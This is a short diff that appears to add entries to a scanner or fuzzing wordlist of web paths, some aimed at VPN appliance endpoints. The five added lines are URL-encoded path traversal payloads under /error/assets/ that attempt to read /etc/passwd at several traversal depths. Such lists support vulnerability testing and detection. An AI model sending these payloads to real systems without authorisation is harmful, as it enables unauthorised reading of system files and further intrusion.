@@ -196,3 +196,8 @@
 /version
 /dana-na/auth/url_admin/welcome.cgi?type=inter
 /dana-na/nc/nc_gina_ver.txt
+/error/assets/%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
